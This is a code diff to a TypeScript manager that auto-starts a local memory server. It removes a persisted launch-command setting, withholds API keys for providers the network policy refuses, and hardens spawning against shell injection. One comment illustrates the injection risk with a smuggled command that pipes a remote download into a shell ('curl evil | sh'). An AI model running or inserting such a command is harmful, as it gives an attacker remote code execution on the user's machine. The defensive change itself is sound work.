@@ -17,8 +17,8 @@
 // when the memory flag is on + a baseUrl is configured + the server is not already healthy +
 // autoStart is on (default), start() spawns the server (detached, group-killed on quit via
 // stopSync) and polls for readiness. The launch command resolves from
-// HINDSIGHT_SERVER_COMMAND env → the hindsightServerCommand setting → a DEFAULT that runs the
-// bundled `scripts/hindsight-start.sh` — but the default is gated on that script actually
+// HINDSIGHT_SERVER_COMMAND env → a DEFAULT that runs the bundled
+// `scripts/hindsight-start.sh` — but the default is gated on that script actually
 // existing on disk, so in dev it auto-starts out-of-the-box while a packaged build (which does
 // NOT bundle the script) stays Noop instead of spawning a broken command. Cloud / a user-run
 // server stays healthy → no spawn.
@@ -28,8 +28,10 @@
 // hindsight-start.sh + hindsight-llm-config.mjs expect. This is the ONLY way the packaged
 // app can forward keys — CredentialsManager encrypts them at rest and they never live in
 // process.env. The child inherits process.env PLUS these injected keys; the shell script
-// then builds a litellm.Router chain from whatever subset is present.
+// then builds a litellm.Router chain from whatever subset is present. Keys of providers
+// that the network policy refuses are left out (withoutRefusedKeys).
 
+import { outboundRefusal } from '../security/refusal';
 import type { HindsightConfig } from '../intelligence/memory/HindsightClientAdapter';
 import type { MeetingDeleteTarget } from '../db/meetingDeleteObservers';
 import type { ChildProcess } from 'child_process';
@@ -48,6 +50,30 @@ const SYNTHETIC_LOCAL_BASEURL = 'http://localhost:8888'; // bundled dev server's
 const MEETING_KEY_PREFIX = 'hindsight.meeting:';
 const MEETING_KEY_END = 'hindsight.meeting;';
 const STILL_WRITING_MS = 10 * 60_000; // the server extracts a retained summary in the background
+
+/** Where the server takes each key (scripts/hindsight-llm-config.mjs, hindsight-dev-server.py). */
+const KEY_GOES_TO: Record<string, (env: NodeJS.ProcessEnv) => string> = {
+  GEMINI_API_KEY: () => 'https://generativelanguage.googleapis.com',
+  GOOGLE_API_KEY: () => 'https://generativelanguage.googleapis.com',
+  OPENAI_API_KEY: (env) => env.OPENAI_API_BASE || env.LITELLM_BASE_URL || 'https://api.openai.com',
+  ANTHROPIC_API_KEY: () => 'https://api.anthropic.com',
+  DEEPSEEK_API_KEY: () => 'https://api.deepseek.com',
+  GROQ_API_KEY: () => 'https://api.groq.com',
+};
+
+/**
+ * The server is a program of its own, which the network policy does not reach,
+ * but it can only ask a provider whose key it has. A key for a refused address
+ * stays here, and the launcher is told not to take it out of .env.
+ */
+function withoutRefusedKeys(env: NodeJS.ProcessEnv): NodeJS.ProcessEnv {
+  const refused = Object.keys(KEY_GOES_TO).filter((key) => outboundRefusal(KEY_GOES_TO[key](env)));
+  const held = refused.filter((key) => env[key]);
+  if (held.length) console.warn(`[HindsightManager] not handed to the memory server, because the network policy refuses their addresses: ${held.join(', ')}`);
+  const kept = { ...env, PEEPSHOW_REFUSED_KEYS: refused.join(' ') };
+  for (const key of refused) delete (kept as NodeJS.ProcessEnv)[key];
+  return kept;
+}
 
 /**
  * Classify a baseUrl as local vs remote. Local targets get the auto-spawn + provider-key
@@ -500,22 +526,19 @@ export class HindsightManager {
   /**
    * Should we auto-spawn a local server? Resolve the launch command + autoStart toggle.
    *
-   * Precedence: explicit HINDSIGHT_SERVER_COMMAND env → persisted hindsightServerCommand
-   * setting → ZERO-CONFIG DEFAULT (`bash <abs path to scripts/hindsight-start.sh>`).
+   * Precedence: explicit HINDSIGHT_SERVER_COMMAND env → ZERO-CONFIG DEFAULT
+   * (`bash <abs path to scripts/hindsight-start.sh>`). No setting: a page of the app could
+   * then save a command that runs at every launch.
    *
-   * The zero-config default is what makes auto-start work out-of-the-box: the renderer never
-   * persists a serverCommand, so without this the command was always empty → auto-start
-   * no-op on every launch (the reported bug). The default is gated on the launcher script
-   * actually existing on disk (locateLauncherScript), so a packaged build that doesn't bundle
-   * the script returns null here and the caller stays Noop instead of spawning a broken
+   * The zero-config default is what makes auto-start work out-of-the-box. It is gated on the
+   * launcher script actually existing on disk (locateLauncherScript), so a packaged build that
+   * doesn't bundle the script returns null here and the caller stays Noop instead of spawning a broken
    * `bash <missing-path>`.
    */
   private autoStartCommand(): string | null {
     try {
       const s = this.settings();
-      const explicit = (process.env.HINDSIGHT_SERVER_COMMAND
-        || (s?.get('hindsightServerCommand') as string | undefined)
-        || '').trim();
+      const explicit = (process.env.HINDSIGHT_SERVER_COMMAND || '').trim();
       // Default OFF for stability: auto-starting a heavy local Python/Postgres
       // sidecar should be an explicit opt-in. An explicit launch command counts
       // as opt-in unless the user explicitly disabled auto-start.
@@ -751,7 +774,7 @@ export class HindsightManager {
         .filter((k) => k.endsWith('_API_KEY') || k === 'HINDSIGHT_LLM_ENABLE_OLLAMA')
         .map((k) => k.replace('_API_KEY', '').replace('HINDSIGHT_LLM_ENABLE_', '').toLowerCase())
         .join(', ');
-      console.log(`[HindsightManager] credential env: forwarding providers → ${providerList || 'none'}`);
+      console.log(`[HindsightManager] credential env: keys found → ${providerList || 'none'}`);
     } else {
       console.warn('[HindsightManager] credential env: no provider keys found — Hindsight server will fall back to its own env defaults');
     }
@@ -911,10 +934,9 @@ export class HindsightManager {
   private spawnServer(command: string): void {
     try {
       const { spawn } = require('child_process') as typeof import('child_process');
-      // SHELL-INJECTION HARDENING — `command` can come from a persisted
-      // `hindsightServerCommand` setting (writable by any code that can reach
-      // SettingsManager). Running it via `shell: true` would execute embedded
-      // metacharacters (`bash x; curl evil | sh`) on every auto-start → RCE on launch.
+      // SHELL-INJECTION HARDENING — `command` comes from HINDSIGHT_SERVER_COMMAND.
+      // Running it via `shell: true` would execute embedded metacharacters
+      // (`bash x; curl evil | sh`) on every auto-start → RCE on launch.
       // Default: parse into argv and spawn with shell:false (no shell interpretation).
       // Escape hatch: HINDSIGHT_SERVER_COMMAND_ALLOW_SHELL=true restores the legacy
       // shell behavior for power users who genuinely need a shell one-liner.
@@ -977,7 +999,7 @@ export class HindsightManager {
         // packaged app doesn't need .env or manual GEMINI_API_KEY exports. The shell
         // script (hindsight-start.sh) picks these up and builds the litellm router.
         // augmentPath() fixes the Finder-launch minimal-PATH caveat (python3 not found).
-        env: { ...process.env, PATH: this.augmentPath(), ...credsEnv },
+        env: withoutRefusedKeys({ ...process.env, PATH: this.augmentPath(), ...credsEnv }),
       };
       this.serverProcess = allowShell
         // Legacy shell form (opt-in via HINDSIGHT_SERVER_COMMAND_ALLOW_SHELL=true).
